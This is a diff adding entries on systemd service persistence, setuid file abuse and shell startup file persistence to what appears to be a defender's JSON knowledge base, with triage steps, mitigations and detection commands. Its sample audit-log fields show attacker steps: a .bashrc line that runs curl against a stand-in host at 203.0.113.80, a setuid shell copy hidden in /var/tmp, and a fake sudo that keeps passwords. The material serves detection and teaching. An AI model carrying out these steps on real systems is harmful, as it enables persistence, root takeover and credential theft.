+                  "value": "/var/tmp/.dbus/refresh",
+                  "why": "Services do not live in /var/tmp, and even less in a hidden folder."
+                },
+                {
+                  "name": "MESSAGE",
+                  "value": "connect to 203.0.113.80:443 failed, retrying"
+                }
+              ]
+            }
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Or change one that is already there",
+            "text": "A small file beside a real service can add a command to it. The real file stays as it was.",
+            "log": {
+              "at": 1,
+              "record": "Audit log, a watched file",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "name",
+                  "value": "/etc/systemd/system/nginx.service.d/override.conf",
+                  "why": "Everything in this folder is added to nginx."
+                },
+                {
+                  "name": "nametype",
+                  "value": "CREATE"
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/bash"
+                }
+              ]
+            }
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "What starts with the server",
+            "value": "systemctl list-unit-files --state=enabled",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Compare it with a server that does the same work."
+          },
+          {
+            "label": "The whole of one service",
+            "value": "systemctl cat nginx",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Shows the file and everything that has been added to it."
+          },
+          {
+            "label": "Services of one person",
+            "value": "~/.config/systemd/user/",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "Lingering is turned on with loginctl enable-linger, so search for that too."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-cron-and-systemd-timer-persistence",
+            "title": "Cron and systemd timer persistence"
+          },
+          {
+            "id": "attack-windows-service-execution",
+            "title": "Windows service execution"
+          },
+          {
+            "id": "attack-cryptojacking",
+            "title": "Cryptojacking"
+          }
+        ],
+        "learn": [
+          {
+            "id": "ref-linux-journalctl-and-linux-logging",
+            "title": "journalctl and Linux logging"
+          },
+          {
+            "id": "ref-linux-auditd-and-linux-auditing",
+            "title": "auditd and Linux auditing"
+          }
+        ]
+      },
+      "related": [
+        "attack-cron-and-systemd-timer-persistence",
+        "attack-windows-service-execution",
+        "attack-cryptojacking",
+        "ref-linux-journalctl-and-linux-logging",
+        "ref-linux-auditd-and-linux-auditing"
+      ],
+      "attack": [
+        {
+          "id": "T1543.002",
+          "name": "Create or Modify System Process: Systemd Service",
+          "url": "https://attack.mitre.org/techniques/T1543/002/"
+        },
+        {
+          "id": "T1569.003",
+          "name": "System Services: Systemctl",
+          "url": "https://attack.mitre.org/techniques/T1569/003/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Linux manual, where unit files live",
+          "url": "https://man7.org/linux/man-pages/man5/systemd.unit.5.html"
+        },
+        {
+          "label": "Linux manual, services",
+          "url": "https://man7.org/linux/man-pages/man5/systemd.service.5.html"
+        },
+        {
+          "label": "Linux manual, systemctl",
+          "url": "https://man7.org/linux/man-pages/man1/systemctl.1.html"
+        },
+        {
+          "label": "Linux manual, lingering",
+          "url": "https://man7.org/linux/man-pages/man1/loginctl.1.html"
+        },
+        {
+          "label": "Linux manual, what auditing records without a rule",
+          "url": "https://man7.org/linux/man-pages/man7/audit.rules.7.html"
+        },
+        {
+          "label": "Elastic, ways to stay on Linux",
+          "url": "https://www.elastic.co/security-labs/primer-on-persistence-mechanisms"
+        },
+        {
+          "label": "MITRE ATT&CK, Systemd Service",
+          "url": "https://attack.mitre.org/techniques/T1543/002/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
+    },
+    {
       "id": "attack-rtp-media-interception-and-injection",
       "kind": "attack",
       "section": "attacks",
@@ -24248,6 +26472,312 @@
       }
     },
     {
+      "id": "attack-setuid-file-abuse",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "linux"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Setuid file abuse",
+      "aliases": [
+        "SUID",
+        "SGID",
+        "setuid binary",
+        "set-user-ID",
+        "chmod u+s",
+        "chmod 4755",
+        "Linux capabilities",
+        "cap_setuid"
+      ],
+      "keywords": [
+        "setuid file abuse",
+        "endpoint and persistence",
+        "suid",
+        "sgid",
+        "setuid binary",
+        "set-user-id",
+        "chmod u+s",
+        "chmod 4755",
+        "linux capabilities",
+        "cap_setuid"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "Every program normally runs with the power of the person who started it. A file with the setuid mark is different: it runs with the power of whoever owns the file. The command that changes your password needs this, as it has to edit a file that only root may touch.",
+      "commonImplementations": [],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1548.001"
+        ],
+        "paths": [
+          "find / -xdev -perm -4000 -type f -ls",
+          "getcap -r / 2>/dev/null",
+          "dpkg -S /path, or rpm -qf /path"
+        ],
+        "implementations": []
+      },
+      "shard": "attacks",
+      "significance": "The mark works for anybody who can start the file. If the wrong program carries it, a visitor to a hacked web page is one command away from root. It is also a quiet way to leave a door open.",
+      "triage": [
+        "List the marked files and compare them with a clean server of the same version. One that no package owns needs an explanation.",
+        "Search the audit log for programs with a euid of 0 and a uid that is something else.",
+        "Look at capabilities as well. A file with cap_setuid can become root and shows no \"s\" in a listing."
+      ],
+      "caveats": "A fresh server has a short list of them, such as passwd, su, sudo and mount. They belong to root, sit in /usr/bin or /usr/lib, and arrive in a package.",
+      "stop": [
+        "Mount /tmp, /var/tmp, /dev/shm and /home with \"nosuid\". The mark is then ignored there.",
+        "Put NoNewPrivileges=yes in the settings of services that face the internet. Nothing they start can gain power this way.",
+        "Take the mark off whatever does not need it, with chmod u-s."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker",
+            "what": "is inside the web server's account",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          },
+          {
+            "name": "A file with the mark",
+            "what": "is owned by root",
+            "icon": "<circle cx=\"8\" cy=\"15\" r=\"4\"/><path d=\"M11 12l9-9M17 6l3 3M14 9l2 2\"/>"
+          },
+          {
+            "name": "Linux server",
+            "what": "does what root says",
+            "icon": "<rect x=\"4\" y=\"3\" width=\"16\" height=\"8\" rx=\"1\"/><rect x=\"4\" y=\"13\" width=\"16\" height=\"8\" rx=\"1\"/><path d=\"M8 7h.01M8 17h.01\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 2,
+            "label": "Look for files with the mark",
+            "text": "One search of the whole disk lists them all.",
+            "log": {
+              "at": 2,
+              "record": "Audit log, a program started",
+              "fields": [
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/find"
+                },
+                {
+                  "name": "a0",
+                  "value": "find"
+                },
+                {
+                  "name": "a1",
+                  "value": "/"
+                },
+                {
+                  "name": "a2",
+                  "value": "-perm",
+                  "why": "Searching by permission is rare. The web server's account has no reason to do it."
+                },
+                {
+                  "name": "a3",
+                  "value": "-4000",
+                  "why": "4000 is the number for the setuid mark."
+                },
+                {
+                  "name": "uid",
+                  "value": "33",
+                  "why": "On Debian and Ubuntu, this is the web server."
+                }
+              ]
+            },
+            "then": "You need an audit rule for programs that are started by service accounts."
+          },
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Start the odd one out",
+            "text": "Most of the list is the same on every server. One was added by hand years ago, to let staff run a backup.",
+            "log": {
+              "at": 2,
+              "record": "Audit log, a program started",
+              "fields": [
+                {
+                  "name": "exe",
+                  "value": "/usr/local/bin/run-backup"
+                },
+                {
+                  "name": "uid",
+                  "value": "33",
+                  "why": "Who asked."
+                },
+                {
+                  "name": "euid",
+                  "value": "0",
+                  "why": "Whose power it runs with. The two differ, and that is the setuid mark at work."
+                }
+              ]
+            }
+          },
+          {
+            "from": 1,
+            "to": 2,
+            "label": "Get a shell from it",
+            "text": "The program starts another one and never checks which. The attacker's choice runs with the same borrowed power.",
+            "log": {
+              "at": 2,
+              "record": "Audit log, a program started",
+              "fields": [
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/bash"
+                },
+                {
+                  "name": "uid",
+                  "value": "33"
+                },
+                {
+                  "name": "euid",
+                  "value": "0",
+                  "why": "A shell with somebody else's power is almost never right."
+                },
+                {
+                  "name": "tty",
+                  "value": "(none)",
+                  "why": "Nobody is sitting at a terminal."
+                }
+              ]
+            }
+          },
+          {
+            "from": 0,
+            "to": 2,
+            "label": "Leave one for next time",
+            "text": "They copy a shell to a quiet folder and put the mark on it. If the web page is mended, the copy still works for any account.",
+            "log": {
+              "at": 2,
+              "record": "Audit log, a program started",
+              "fields": [
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/chmod"
+                },
+                {
+                  "name": "a1",
+                  "value": "4755",
+                  "why": "The first digit is the mark. An ordinary program has three digits, 755."
+                },
+                {
+                  "name": "a2",
+                  "value": "/var/tmp/.fontcache",
+                  "why": "Hidden, and in a folder that everybody can write to."
+                },
+                {
+                  "name": "euid",
+                  "value": "0"
+                }
+              ]
+            }
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "Marked files",
+            "value": "find / -xdev -perm -4000 -type f -ls",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Use -2000 for the group version. -xdev stays on one disk, so run it for each."
+          },
+          {
+            "label": "Files with capabilities",
+            "value": "getcap -r / 2>/dev/null",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "The list should be short."
+          },
+          {
+            "label": "Does a package own it?",
+            "value": "dpkg -S /path, or rpm -qf /path",
+            "platform": "Linux",
+            "kind": "command",
+            "note": "Debian and Ubuntu, then Red Hat."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-sudo-abuse",
+            "title": "Sudo abuse"
+          },
+          {
+            "id": "attack-web-shell",
+            "title": "Web shell"
+          },
+          {
+            "id": "attack-container-escape",
+            "title": "Container escape"
+          }
+        ],
+        "learn": [
+          {
+            "id": "ref-linux-auditd-and-linux-auditing",
+            "title": "auditd and Linux auditing"
+          },
+          {
+            "id": "ref-linux-linux-search-and-text-utilities-grep-find-awk-and-sed",
+            "title": "Linux search and text utilities: grep, find, awk and sed"
+          }
+        ]
+      },
+      "related": [
+        "attack-sudo-abuse",
+        "attack-web-shell",
+        "attack-container-escape",
+        "ref-linux-auditd-and-linux-auditing",
+        "ref-linux-linux-search-and-text-utilities-grep-find-awk-and-sed"
+      ],
+      "attack": [
+        {
+          "id": "T1548.001",
+          "name": "Abuse Elevation Control Mechanism: Setuid and Setgid",
+          "url": "https://attack.mitre.org/techniques/T1548/001/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Linux manual, what happens when a program starts",
+          "url": "https://man7.org/linux/man-pages/man2/execve.2.html"
+        },
+        {
+          "label": "Linux manual, capabilities",
+          "url": "https://man7.org/linux/man-pages/man7/capabilities.7.html"
+        },
+        {
+          "label": "Linux manual, NoNewPrivileges for a service",
+          "url": "https://man7.org/linux/man-pages/man5/systemd.exec.5.html"
+        },
+        {
+          "label": "Linux audit, what each field means",
+          "url": "https://github.com/linux-audit/audit-documentation/blob/main/specs/fields/field-dictionary.csv"
+        },
+        {
+          "label": "Elastic, a rule for the setuid mark",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/privilege_escalation_setuid_setgid_bit_set_via_chmod.toml"
+        },
+        {
+          "label": "MITRE ATT&CK, Setuid and Setgid",
+          "url": "https://attack.mitre.org/techniques/T1548/001/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
+    },
+    {
       "id": "attack-shadow-credentials",
       "kind": "attack",
       "section": "attacks",
@@ -24476,6 +27006,280 @@
           }
         ]
       }
+    },
+    {
+      "id": "attack-shell-startup-file-persistence",
+      "kind": "attack",
+      "section": "attacks",
+      "platforms": [
+        "linux",
+        "macos"
+      ],
+      "domains": [
+        "endpoint"
+      ],
+      "title": "Shell startup file persistence",
+      "aliases": [
+        ".bashrc",
+        ".bash_profile",
+        ".zshrc",
+        ".zshenv",
+        ".profile",
+        "/etc/profile.d",
+        "bash alias",
+        "dotfiles"
+      ],
+      "keywords": [
+        "shell startup file persistence",
+        "endpoint and persistence",
+        ".bashrc",
+        ".bash_profile",
+        ".zshrc",
+        ".zshenv",
+        ".profile",
+        "/etc/profile.d",
+        "bash alias",
+        "dotfiles"
+      ],
+      "categories": [
+        "attacks",
+        "endpoint-and-persistence"
+      ],
+      "summary": "When you open a terminal on Linux or a Mac, the shell first reads a few small files in your home folder. People use them for colours and shortcuts. Each line in them is a command, and the shell runs every one without a word.",
+      "commonImplementations": [],
+      "identifiers": {
+        "ports": [],
+        "filenames": [],
+        "attackIds": [
+          "T1546.004"
+        ],
+        "paths": [
+          "~/.bashrc, ~/.bash_profile, ~/.profile and ~/.bash_logout",
+          "~/.zshenv, ~/.zprofile, ~/.zshrc and ~/.zlogin",
+          "/etc/profile, /etc/profile.d/ and /etc/bash.bashrc"
+        ],
+        "implementations": []
+      },
+      "shard": "attacks",
+      "significance": "One added line runs each time that person signs in, and it needs no special rights. If the person is an administrator, the attacker gets a fresh start whenever they come to work.",
+      "triage": [
+        "Read each startup file to its last line, and look for curl, wget, base64, eval, or a program in a hidden folder.",
+        "Compare the files with /etc/skel, which holds the ones that a new account is given.",
+        "Look for a .bash_profile that is new. Bash reads the first of .bash_profile, .bash_login and .profile and skips the others, so a new one can take over."
+      ],
+      "caveats": "Tools for developers add lines here all the time, such as Homebrew, conda and nvm, and most leave a comment with their name. Setup tools change the files in /etc/profile.d for everybody, on a day when something was installed.",
+      "stop": [
+        "To look round an account that you do not trust, use root or another account, and read the files. Signing in as that person would run them.",
+        "Keep administrators' startup files in version control, so that a new line shows up as a change.",
+        "Keep home folders private. If a file here can be written to by other people, any of them can add a line."
+      ],
+      "walk": {
+        "places": [
+          {
+            "name": "Attacker",
+            "what": "has got into Sam's account",
+            "icon": "<circle cx=\"12\" cy=\"8\" r=\"4\"/><path d=\"M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7\"/>"
+          },
+          {
+            "name": "Sam's home folder",
+            "what": "holds the startup files",
+            "icon": "<rect x=\"3\" y=\"4\" width=\"18\" height=\"16\" rx=\"1\"/><path d=\"M3 9h18M6.5 6.5h.01M9.5 6.5h.01\"/>"
+          },
+          {
+            "name": "Sam",
+            "what": "an administrator",
+            "icon": "<rect x=\"4\" y=\"5\" width=\"16\" height=\"11\" rx=\"1\"/><path d=\"M2 19h20\"/>"
+          }
+        ],
+        "steps": [
+          {
+            "from": 0,
+            "to": 1,
+            "label": "Add one line to .bashrc",
+            "text": "It goes at the very end, sometimes after a hundred empty lines, so that nobody scrolls down to it.",
+            "log": {
+              "at": 1,
+              "record": "Audit log, a watched file",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "name",
+                  "value": "/home/sam/.bashrc"
+                },
+                {
+                  "name": "nametype",
+                  "value": "NORMAL",
+                  "why": "The file was already there and has been changed."
+                },
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/python3.12",
+                  "why": "People change this file with an editor, such as vim or nano."
+                },
+                {
+                  "name": "auid",
+                  "value": "1000"
+                },
+                {
+                  "name": "key",
+                  "value": "shellrc"
+                }
+              ]
+            },
+            "then": "Nobody watches these files unless they ask to. Add a rule for each home folder that matters."
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Sign in on Monday",
+            "text": "Sam opens a terminal. Bash reads the file from top to bottom and does what it says.",
+            "log": {
+              "at": 1,
+              "record": "systemd journal",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "SYSLOG_IDENTIFIER",
+                  "value": "sshd"
+                },
+                {
+                  "name": "MESSAGE",
+                  "value": "Accepted publickey for sam from 10.0.4.15 port 50212 ssh2"
+                }
+              ]
+            },
+            "then": "This is a true sign-in, by the right person. Look at what comes next."
+          },
+          {
+            "from": 1,
+            "to": 0,
+            "label": "The line runs",
+            "text": "It fetches the attacker's program in the background. Sam sees the usual prompt.",
+            "log": {
+              "at": 1,
+              "record": "Audit log, a program started",
+              "phrase": "on the server",
+              "fields": [
+                {
+                  "name": "exe",
+                  "value": "/usr/bin/curl"
+                },
+                {
+                  "name": "auid",
+                  "value": "1000"
+                },
+                {
+                  "name": "tty",
+                  "value": "pts0"
+                },
+                {
+                  "name": "a1",
+                  "value": "-fsSL"
+                },
+                {
+                  "name": "a2",
+                  "value": "http://203.0.113.80/s",
+                  "why": "It started in the same second as the sign-in. Nobody types that fast."
+                }
+              ]
+            }
+          },
+          {
+            "from": 2,
+            "to": 1,
+            "label": "Type sudo",
+            "text": "The file can also hold a false \"sudo\". It asks for the password, keeps it, and passes it on to the real one.",
+            "quiet": "The real sudo writes its usual line, so everything looks right. \"type sudo\" shows what is truly being run."
+          }
+        ]
+      },
+      "locationGuide": {
+        "summary": "",
+        "items": [
+          {
+            "label": "One person, bash",
+            "value": "~/.bashrc, ~/.bash_profile, ~/.profile and ~/.bash_logout",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "The last one runs on the way out."
+          },
+          {
+            "label": "One person, zsh",
+            "value": "~/.zshenv, ~/.zprofile, ~/.zshrc and ~/.zlogin",
+            "platform": "macOS",
+            "kind": "path",
+            "note": "Terminal has used zsh since macOS 10.15."
+          },
+          {
+            "label": "Everybody",
+            "value": "/etc/profile, /etc/profile.d/ and /etc/bash.bashrc",
+            "platform": "Linux",
+            "kind": "path",
+            "note": "Only root can change these. Red Hat has /etc/bashrc."
+          }
+        ]
+      },
+      "relationships": {
+        "attacks": [
+          {
+            "id": "attack-ssh-authorized-keys-persistence",
+            "title": "SSH authorized_keys persistence"
+          },
+          {
+            "id": "attack-cron-and-systemd-timer-persistence",
+            "title": "Cron and systemd timer persistence"
+          },
+          {
+            "id": "attack-launchagent-and-launchdaemon-persistence",
+            "title": "LaunchAgent and LaunchDaemon persistence"
+          }
+        ],
+        "artefacts": [
+          {
+            "id": "artefact-shell-history",
+            "title": "Shell history"
+          }
+        ],
+        "learn": [
+          {
+            "id": "ref-linux-auditd-and-linux-auditing",
+            "title": "auditd and Linux auditing"
+          }
+        ]
+      },
+      "related": [
+        "attack-ssh-authorized-keys-persistence",
+        "attack-cron-and-systemd-timer-persistence",
+        "attack-launchagent-and-launchdaemon-persistence",
+        "artefact-shell-history",
+        "ref-linux-auditd-and-linux-auditing"
+      ],
+      "attack": [
+        {
+          "id": "T1546.004",
+          "name": "Event Triggered Execution: Unix Shell Configuration Modification",
+          "url": "https://attack.mitre.org/techniques/T1546/004/"
+        }
+      ],
+      "sources": [
+        {
+          "label": "Bash manual, startup files",
+          "url": "https://www.gnu.org/software/bash/manual/html_node/Bash-Startup-Files.html"
+        },
+        {
+          "label": "Elastic, a rule for changed startup files",
+          "url": "https://github.com/elastic/detection-rules/blob/main/rules/linux/persistence_shell_configuration_modification.toml"
+        },
+        {
+          "label": "Elastic, ways to stay on Linux",
+          "url": "https://www.elastic.co/security-labs/primer-on-persistence-mechanisms"
+        },
+        {
+          "label": "MITRE ATT&CK, Unix Shell Configuration Modification",
+          "url": "https://attack.mitre.org/techniques/T1546/004/"
+        }
+      ],
+      "lastReviewed": "2026-12-28"
     },
     {
       "id": "attack-silver-ticket",
@@ -27050,7 +29854,7 @@
                 }
               ]
             },
-            "then": "Ask for it with the rule \"-w /etc/sudoers.d -p wa -k sudoers\", and a second one for the main file."
+            "then": "Ask for it with the rule \"-a always,exit -F arch=b64 -F dir=/etc/sudoers.d -F perm=wa -F key=sudoers\", and a second one for the main file."
           }
         ]
       },
@@ -27144,7 +29948,7 @@
           "url": "https://attack.mitre.org/techniques/T1548/003/"
         }
       ],
-      "lastReviewed": "2026-12-27"
+      "lastReviewed": "2026-12-28"
     },
     {
       "id": "attack-supply-chain-compromise",
